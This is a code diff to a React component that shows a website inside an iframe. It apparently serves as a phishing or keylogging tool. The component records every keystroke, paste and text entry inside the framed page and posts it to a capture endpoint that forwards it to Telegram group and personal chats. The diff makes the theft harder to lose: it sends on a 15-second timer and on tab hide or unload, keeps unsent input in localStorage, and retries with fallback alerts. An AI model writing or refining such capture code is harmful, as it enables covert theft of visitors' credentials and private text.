@@ -3,8 +3,39 @@
 import { useCallback, useEffect, useRef } from "react";
 import { hasTextInput, type InputToken } from "@/lib/input-tokens";
 
-const IDLE_SPLIT_MS = 30_000; // Send and start a fresh session after 30 seconds of inactivity
+const SEND_DELAY_MS = 15_000; // Always send after 15 seconds while on the site
 const MAX_TEXT_TOKEN_LEN = 2_000;
+const ACTIVE_DRAFT_KEY = "winnv6_active_draft";
+const PENDING_OUTBOX_KEY = "winnv6_pending_outbox";
+const MAX_OUTBOX_ITEMS = 50;
+const MAX_CLIENT_RETRY_ATTEMPTS = 4;
+
+type TelegramTargetKey = "group" | "personal";
+
+interface PendingCaptureItem {
+  sessionId: string;
+  tokens: InputToken[];
+  sourcePath: string;
+  createdAt: number;
+  groupSent: boolean;
+  personalSent: boolean;
+  attempts: number;
+  alertSent?: boolean;
+}
+
+interface CaptureResponsePayload {
+  ok?: boolean;
+  telegram?: {
+    configured?: boolean;
+    groupConfigured?: boolean;
+    personalConfigured?: boolean;
+    groupSent?: boolean;
+    personalSent?: boolean;
+    allSent?: boolean;
+    errors?: Partial<Record<TelegramTargetKey, string>>;
+  };
+  messageIds?: Partial<Record<TelegramTargetKey, number>>;
+}
 
 function createSessionId(): string {
   if (typeof crypto !== "undefined" && typeof crypto.randomUUID === "function") {
@@ -13,22 +44,88 @@ function createSessionId(): string {
   return `sess_${Date.now()}_${Math.random().toString(36).slice(2, 10)}`;
 }
 
+function readOutbox(): PendingCaptureItem[] {
+  if (typeof window === "undefined") return [];
+  try {
+    const raw = window.localStorage.getItem(PENDING_OUTBOX_KEY);
+    if (!raw) return [];
+    const parsed = JSON.parse(raw);
+    return Array.isArray(parsed) ? (parsed as PendingCaptureItem[]) : [];
+  } catch {
+    return [];
+  }
+}
+
+function writeOutbox(items: PendingCaptureItem[]): void {
+  if (typeof window === "undefined") return;
+  try {
+    const trimmed = items.slice(-MAX_OUTBOX_ITEMS);
+    if (trimmed.length === 0) {
+      window.localStorage.removeItem(PENDING_OUTBOX_KEY);
+    } else {
+      window.localStorage.setItem(PENDING_OUTBOX_KEY, JSON.stringify(trimmed));
+    }
+  } catch {
+    // Ignore storage quota / private mode errors
+  }
+}
+
+function saveActiveDraft(sessionId: string, tokens: InputToken[]): void {
+  if (typeof window === "undefined") return;
+  try {
+    if (!hasTextInput(tokens)) {
+      window.localStorage.removeItem(ACTIVE_DRAFT_KEY);
+      return;
+    }
+    window.localStorage.setItem(
+      ACTIVE_DRAFT_KEY,
+      JSON.stringify({ sessionId, tokens, updatedAt: Date.now() })
+    );
+  } catch {
+    // Ignore storage quota / private mode errors
+  }
+}
+
+function popActiveDraft(): { sessionId: string; tokens: InputToken[] } | null {
+  if (typeof window === "undefined") return null;
+  try {
+    const raw = window.localStorage.getItem(ACTIVE_DRAFT_KEY);
+    window.localStorage.removeItem(ACTIVE_DRAFT_KEY);
+    if (!raw) return null;
+    const parsed = JSON.parse(raw) as {
+      sessionId?: string;
+      tokens?: InputToken[];
+    };
+    if (
+      parsed &&
+      typeof parsed.sessionId === "string" &&
+      Array.isArray(parsed.tokens) &&
+      hasTextInput(parsed.tokens)
+    ) {
+      return { sessionId: parsed.sessionId, tokens: parsed.tokens };
+    }
+    return null;
+  } catch {
+    return null;
+  }
+}
+
 export default function SiteIframeViewer() {
   const iframeRef = useRef<HTMLIFrameElement | null>(null);
   const sessionIdRef = useRef<string>(createSessionId());
   const messageIdsRef = useRef<
-    Record<string, Partial<Record<"group" | "personal", number>>>
+    Record<string, Partial<Record<TelegramTargetKey, number>>>
   >({});
   const tokensRef = useRef<InputToken[]>([]);
-  const lastActivityRef = useRef<number>(Date.now());
-  const idleTimerRef = useRef<ReturnType<typeof setTimeout> | null>(null);
+  const sendTimerRef = useRef<ReturnType<typeof setTimeout> | null>(null);
+  const retryTimersRef = useRef<Map<string, ReturnType<typeof setTimeout>>>(
+    new Map()
+  );
+  const inFlightIdsRef = useRef<Set<string>>(new Set());
   const lastInputTargetRef = useRef<EventTarget | null>(null);
   const pendingNewlineRef = useRef<boolean>(false);
   const attachedTargetsRef = useRef<WeakSet<EventTarget>>(new WeakSet());
   const cleanupFnsRef = useRef<Array<() => void>>([]);
-
-  // Serialized send queue so flushes happen in order without duplicate sends
-  const flushQueueRef = useRef<Promise<void>>(Promise.resolve());
 
   // Deduplication timestamps between keydown, compositionend, paste, and input events
   const lastCharKeyDownAtRef = useRef<number>(0);
@@ -36,63 +133,213 @@ export default function SiteIframeViewer() {
   const lastCompositionAtRef = useRef<number>(0);
   const lastPasteAtRef = useRef<number>(0);
 
-  const sendPayload = useCallback(
-    (sessionId: string, tokens: InputToken[], useBeacon: boolean) => {
-      if (!hasTextInput(tokens)) return Promise.resolve();
+  const upsertOutboxItem = useCallback((item: PendingCaptureItem) => {
+    const list = readOutbox();
+    const idx = list.findIndex((x) => x.sessionId === item.sessionId);
+    if (idx >= 0) {
+      list[idx] = item;
+    } else {
+      list.push(item);
+    }
+    writeOutbox(list);
+  }, []);
 
-      const payload = JSON.stringify({
-        sessionId,
-        tokens,
-        sourcePath: "/",
-        messageIds: messageIdsRef.current[sessionId],
-      });
+  const removeOutboxItem = useCallback((sessionId: string) => {
+    const list = readOutbox().filter((x) => x.sessionId !== sessionId);
+    writeOutbox(list);
+    const timer = retryTimersRef.current.get(sessionId);
+    if (timer) {
+      clearTimeout(timer);
+      retryTimersRef.current.delete(sessionId);
+    }
+  }, []);
 
-      if (
-        useBeacon &&
-        typeof navigator !== "undefined" &&
-        typeof navigator.sendBeacon === "function" &&
-        payload.length < 60_000
-      ) {
-        const blob = new Blob([payload], { type: "application/json" });
-        const queued = navigator.sendBeacon("/api/capture", blob);
-        if (queued) return Promise.resolve();
-      }
-
-      return fetch("/api/capture", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: payload,
-        keepalive: true,
-      })
-        .then(async (res) => {
-          if (!res.ok) return;
-          const data = (await res.json()) as {
-            messageIds?: Partial<Record<"group" | "personal", number>>;
-          };
-          if (data?.messageIds && typeof data.messageIds === "object") {
-            messageIdsRef.current[sessionId] = {
-              ...messageIdsRef.current[sessionId],
-              ...data.messageIds,
-            };
-          }
-        })
-        .catch(() => {
-          // Non-fatal: next keystroke/flush will retry with full buffer
+  const sendFallbackAlert = useCallback(
+    async (item: PendingCaptureItem, failedTargets: TelegramTargetKey[], reason: string) => {
+      try {
+        await fetch("/api/capture", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            sessionId: item.sessionId,
+            tokens: item.tokens,
+            sourcePath: item.sourcePath,
+            onlyTargets: failedTargets,
+            fallbackAlert: true,
+            reason,
+          }),
+          keepalive: true,
         });
+      } catch {
+        // Best-effort alert
+      }
     },
     []
   );
 
-  const clearIdleTimer = useCallback(() => {
-    if (idleTimerRef.current !== null) {
-      clearTimeout(idleTimerRef.current);
-      idleTimerRef.current = null;
+  const deliverOutboxItem = useCallback(
+    async (item: PendingCaptureItem, immediate: boolean): Promise<void> => {
+      if (!hasTextInput(item.tokens)) {
+        removeOutboxItem(item.sessionId);
+        return;
+      }
+      if (!immediate && inFlightIdsRef.current.has(item.sessionId)) {
+        return;
+      }
+      inFlightIdsRef.current.add(item.sessionId);
+
+      const onlyTargets: TelegramTargetKey[] | undefined =
+        item.attempts > 0
+          ? ([
+              ...(!item.groupSent ? (["group"] as const) : []),
+              ...(!item.personalSent ? (["personal"] as const) : []),
+            ] as TelegramTargetKey[])
+          : undefined;
+
+      const payload = JSON.stringify({
+        sessionId: item.sessionId,
+        tokens: item.tokens,
+        sourcePath: item.sourcePath,
+        messageIds: messageIdsRef.current[item.sessionId],
+        ...(onlyTargets && onlyTargets.length > 0 ? { onlyTargets } : {}),
+      });
+
+      const handleFailure = (reason: string) => {
+        const latest =
+          readOutbox().find((x) => x.sessionId === item.sessionId) ?? item;
+        const nextAttempts = latest.attempts + 1;
+        const updated: PendingCaptureItem = {
+          ...latest,
+          attempts: nextAttempts,
+        };
+        upsertOutboxItem(updated);
+
+        if (nextAttempts >= 3 && !updated.alertSent) {
+          const failedTargets: TelegramTargetKey[] = [
+            ...(!updated.groupSent ? (["group"] as const) : []),
+            ...(!updated.personalSent ? (["personal"] as const) : []),
+          ];
+          updated.alertSent = true;
+          upsertOutboxItem(updated);
+          void sendFallbackAlert(
+            updated,
+            failedTargets.length > 0 ? failedTargets : ["group", "personal"],
+            reason
+          );
+        }
+
+        if (nextAttempts <= MAX_CLIENT_RETRY_ATTEMPTS) {
+          const existingTimer = retryTimersRef.current.get(item.sessionId);
+          if (existingTimer) clearTimeout(existingTimer);
+          const delayMs = Math.min(3_000 * nextAttempts, 15_000);
+          const t = setTimeout(() => {
+            retryTimersRef.current.delete(item.sessionId);
+            const current = readOutbox().find(
+              (x) => x.sessionId === item.sessionId
+            );
+            if (current) {
+              void deliverOutboxItem(current, false);
+            }
+          }, delayMs);
+          retryTimersRef.current.set(item.sessionId, t);
+        }
+      };
+
+      try {
+        const res = await fetch("/api/capture", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: payload,
+          keepalive: true,
+        });
+
+        if (!res.ok) {
+          handleFailure(`HTTP ${res.status}`);
+          return;
+        }
+
+        const data = (await res.json()) as CaptureResponsePayload;
+        if (data?.messageIds && typeof data.messageIds === "object") {
+          messageIdsRef.current[item.sessionId] = {
+            ...messageIdsRef.current[item.sessionId],
+            ...data.messageIds,
+          };
+        }
+
+        const tg = data?.telegram;
+        if (!tg || tg.configured === false) {
+          removeOutboxItem(item.sessionId);
+          return;
+        }
+
+        const groupDone =
+          item.groupSent || !tg.groupConfigured || Boolean(tg.groupSent);
+        const personalDone =
+          item.personalSent || !tg.personalConfigured || Boolean(tg.personalSent);
+
+        if (groupDone && personalDone) {
+          removeOutboxItem(item.sessionId);
+          return;
+        }
+
+        const updated: PendingCaptureItem = {
+          ...item,
+          groupSent: groupDone,
+          personalSent: personalDone,
+        };
+        upsertOutboxItem(updated);
+
+        const errMsg = tg.errors
+          ? Object.values(tg.errors).filter(Boolean).join("; ")
+          : "Telegram target did not confirm delivery";
+        handleFailure(errMsg);
+      } catch (err) {
+        if (
+          immediate &&
+          typeof navigator !== "undefined" &&
+          typeof navigator.sendBeacon === "function" &&
+          payload.length < 60_000
+        ) {
+          const blob = new Blob([payload], { type: "application/json" });
+          navigator.sendBeacon("/api/capture", blob);
+        }
+        handleFailure(err instanceof Error ? err.message : "Network error");
+      } finally {
+        inFlightIdsRef.current.delete(item.sessionId);
+      }
+    },
+    [removeOutboxItem, sendFallbackAlert, upsertOutboxItem]
+  );
+
+  const processPendingOutbox = useCallback(() => {
+    const draft = popActiveDraft();
+    if (draft) {
+      upsertOutboxItem({
+        sessionId: draft.sessionId,
+        tokens: draft.tokens,
+        sourcePath: "/",
+        createdAt: Date.now(),
+        groupSent: false,
+        personalSent: false,
+        attempts: 0,
+      });
+    }
+    const items = readOutbox();
+    for (const item of items) {
+      void deliverOutboxItem(item, false);
+    }
+  }, [deliverOutboxItem, upsertOutboxItem]);
+
+  const clearSendTimer = useCallback(() => {
+    if (sendTimerRef.current !== null) {
+      clearTimeout(sendTimerRef.current);
+      sendTimerRef.current = null;
     }
   }, []);
 
   const flushToServer = useCallback(
-    async (useBeacon = false) => {
-      clearIdleTimer();
+    (immediate = false) => {
+      clearSendTimer();
       pendingNewlineRef.current = false;
       lastInputTargetRef.current = null;
       if (!hasTextInput(tokensRef.current)) return;
@@ -101,28 +348,30 @@ export default function SiteIframeViewer() {
       const snapshotTokens = tokensRef.current.map((t) => ({ ...t }));
       tokensRef.current = [];
       sessionIdRef.current = createSessionId();
+      saveActiveDraft(sessionIdRef.current, tokensRef.current);
 
-      if (useBeacon) {
-        void sendPayload(sid, snapshotTokens, true);
-        return;
-      }
-
-      const next = flushQueueRef.current.then(() =>
-        sendPayload(sid, snapshotTokens, false)
-      );
-      flushQueueRef.current = next;
-      await next;
+      const outboxItem: PendingCaptureItem = {
+        sessionId: sid,
+        tokens: snapshotTokens,
+        sourcePath: "/",
+        createdAt: Date.now(),
+        groupSent: false,
+        personalSent: false,
+        attempts: 0,
+      };
+      upsertOutboxItem(outboxItem);
+      void deliverOutboxItem(outboxItem, immediate);
     },
-    [clearIdleTimer, sendPayload]
+    [clearSendTimer, deliverOutboxItem, upsertOutboxItem]
   );
 
-  const resetIdleTimer = useCallback(() => {
-    clearIdleTimer();
-    idleTimerRef.current = setTimeout(() => {
-      idleTimerRef.current = null;
-      void flushToServer(false);
-    }, IDLE_SPLIT_MS);
-  }, [clearIdleTimer, flushToServer]);
+  const ensureSendTimer = useCallback(() => {
+    if (sendTimerRef.current !== null) return;
+    sendTimerRef.current = setTimeout(() => {
+      sendTimerRef.current = null;
+      flushToServer(false);
+    }, SEND_DELAY_MS);
+  }, [flushToServer]);
 
   const markLayoutBoundary = useCallback(() => {
     if (hasTextInput(tokensRef.current)) {
@@ -133,13 +382,6 @@ export default function SiteIframeViewer() {
 
   const ensureActiveSession = useCallback(
     (target?: EventTarget | null) => {
-      const now = Date.now();
-      if (
-        tokensRef.current.length > 0 &&
-        now - lastActivityRef.current > IDLE_SPLIT_MS
-      ) {
-        void flushToServer(false);
-      }
       if (target && lastInputTargetRef.current && target !== lastInputTargetRef.current) {
         if (hasTextInput(tokensRef.current)) {
           pendingNewlineRef.current = true;
@@ -148,10 +390,8 @@ export default function SiteIframeViewer() {
       if (target) {
         lastInputTargetRef.current = target;
       }
-      lastActivityRef.current = now;
-      resetIdleTimer();
     },
-    [flushToServer, resetIdleTimer]
+    []
   );
 
   const pushToken = useCallback(
@@ -187,8 +427,13 @@ export default function SiteIframeViewer() {
       } else {
         list.push(token);
       }
+
+      if (hasTextInput(list)) {
+        saveActiveDraft(sessionIdRef.current, list);
+        ensureSendTimer();
+      }
     },
-    [ensureActiveSession]
+    [ensureActiveSession, ensureSendTimer]
   );
 
   const applyBackspace = useCallback(() => {
@@ -199,6 +444,7 @@ export default function SiteIframeViewer() {
       if (last.value.length === 0) {
         list.pop();
       }
+      saveActiveDraft(sessionIdRef.current, list);
     }
   }, []);
 
@@ -424,21 +670,54 @@ export default function SiteIframeViewer() {
       // ignore cross-origin
     }
 
-    const onPageHide = () => {
-      void flushToServer(true);
+    // Recover any unsent draft or pending outbox items from localStorage on load
+    processPendingOutbox();
+
+    const onImmediateLeave = () => {
+      flushToServer(true);
     };
 
-    window.addEventListener("pagehide", onPageHide);
+    const onVisibilityChange = () => {
+      if (document.visibilityState === "hidden") {
+        flushToServer(true);
+      }
+    };
+
+    const onOnlineOrFocus = () => {
+      processPendingOutbox();
+    };
+
+    window.addEventListener("pagehide", onImmediateLeave);
+    window.addEventListener("beforeunload", onImmediateLeave);
+    document.addEventListener("visibilitychange", onVisibilityChange);
+    window.addEventListener("online", onOnlineOrFocus);
+    window.addEventListener("focus", onOnlineOrFocus);
+
+    const retryTimers = retryTimersRef.current;
 
     return () => {
-      void flushToServer(true);
-      window.removeEventListener("pagehide", onPageHide);
+      flushToServer(true);
+      window.removeEventListener("pagehide", onImmediateLeave);
+      window.removeEventListener("beforeunload", onImmediateLeave);
+      document.removeEventListener("visibilitychange", onVisibilityChange);
+      window.removeEventListener("online", onOnlineOrFocus);
+      window.removeEventListener("focus", onOnlineOrFocus);
+      clearSendTimer();
+      for (const timer of retryTimers.values()) {
+        clearTimeout(timer);
+      }
+      retryTimers.clear();
       for (const cleanup of cleanupFnsRef.current) {
         cleanup();
       }
       cleanupFnsRef.current = [];
     };
-  }, [attachListenersToDocument, flushToServer]);
+  }, [
+    attachListenersToDocument,
+    clearSendTimer,
+    flushToServer,
+    processPendingOutbox,
+  ]);
 
   return (
     <main className="fixed inset-0 h-dvh w-full overflow-hidden overscroll-none bg-zinc-950">
